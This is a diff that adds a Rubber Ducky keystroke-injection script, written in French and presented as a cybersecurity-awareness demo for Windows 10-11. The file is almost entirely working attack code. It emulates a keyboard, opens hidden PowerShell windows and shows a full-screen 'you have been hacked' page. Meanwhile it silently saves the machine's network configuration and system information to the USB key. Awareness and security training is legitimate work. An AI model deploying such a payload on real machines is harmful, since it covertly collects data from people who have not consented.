@@ -1,0 +1,74 @@
+REM ------------------------------------------------------------
+REM TITRE : Script de sensibilisation à la cyber sécurité
+REM Description : Ce script simule une attaque rapide. L’attaquant n’a qu’à insérer la Rubber Ducky pendant environ 10 secondes.
+REM Description : Durant ce laps de temps, la clé collecte discrètement des informations système sensibles, tout en affichant un message visuel de type "Vous avez été piraté" à des fins de sensibilisation.
+REM Cible : Windows 10-11
+REM Auteur : Pierre ZINS
+REM ------------------------------------------------------------
+
+REM Étape 1 : La Rubber Ducky est configurée en mode attaque, en simulant à la fois un clavier (HID - Human Interface Device) et un périphérique de stockage USB.
+REM Cela permet d’interagir avec le système comme un clavier tout en enregistrant les données collectées directement sur la clé.
+ATTACKMODE HID STORAGE
+
+REM Étape 2 : PowerShell est lancé en mode caché à l’aide du raccourci Windows + R.
+REM Une pause de 1,5 seconde est ensuite appliquée pour garantir le bon chargement de la console.
+GUI r
+DELAY 300
+STRING powershell -w h
+ENTER
+DELAY 1500
+
+REM Étape 3 : Identification automatique de la lettre du lecteur USB contenant le fichier index.html.
+REM Cette détection permet de cibler dynamiquement la bonne clé USB, évitant ainsi tout risque d’écriture accidentelle sur le disque système local.
+STRING $v=Get-PSDrive -PSProvider FileSystem | ?{Test-Path "$($_.Root)index.html"}
+ENTER
+DELAY 300
+
+REM Étape 4 : La page HTML de sensibilisation, stockée sur la clé USB (index.html), est ouverte à l’aide de PowerShell.
+REM Elle est ensuite affichée en plein écran (via la touche F11) afin de simuler un scénario d’attaque de manière visuelle et immersive.
+STRING Start-Process "$($v.Root)index.html";exit
+ENTER
+DELAY 600
+F11
+DELAY 600
+
+REM Étape 5 : Ouverture d’une nouvelle instance PowerShell en mode caché, afin de poursuivre les actions sans alerter l’utilisateur.
+REM Une seconde détection de la lettre du lecteur USB est effectuée, garantissant que les données seront bien enregistrées sur la bonne clé, même si l’environnement a changé entre-temps.
+GUI r
+DELAY 300
+STRING powershell -w h
+ENTER
+DELAY 1500
+STRING $v=Get-PSDrive -PSProvider FileSystem | ?{Test-Path "$($_.Root)index.html"}
+ENTER
+DELAY 300
+
+REM Étape 6 : Le script récupère le nom de l’ordinateur (hostname) ainsi que la date et l’heure actuelle, au format année-mois-jour_heure-minute-secondes.
+REM Ces éléments seront utilisés pour créer un nom de fichier unique afin d’enregistrer les informations système de la machine cible.
+STRING $pc=hostname;$date=Get-Date -f yyyyMMdd_HHmmss
+ENTER
+DELAY 200
+
+REM Étape 7 : Un chemin de fichier est construit dynamiquement à partir de la lettre du lecteur USB détecté, du nom de l’ordinateur et de la date.
+REM Cela permet de générer un fichier log unique (ex. : F:\PC-NAME_20250708_094500.txt) dans lequel seront enregistrées les données récoltées.
+STRING $f="$($v.Root)\$pc"+"_"+$date+".txt"
+ENTER
+DELAY 200
+
+REM Étape 8 : Les informations système et réseau sont collectées dans ce fichier.
+REM Le tout est réalisé de manière silencieuse pour ne pas alerter l'utilisateur.
+STRING ipconfig /all >> $f
+ENTER
+DELAY 800
+STRING Get-ComputerInfo >> $f
+ENTER
+DELAY 800
+STRING EXIT
+DELAY 200
+ENTER
+
+REM ------------------------------------------------------------
+REM Délai total estimé d’exécution du script : environ 10 secondes
+REM Temps total de pauses (DELAY) accumulées : environ 6.1 secondes
+REM Ces délais permettent de garantir la stabilité des actions sans ralentir excessivement le déroulement global.
+REM ------------------------------------------------------------
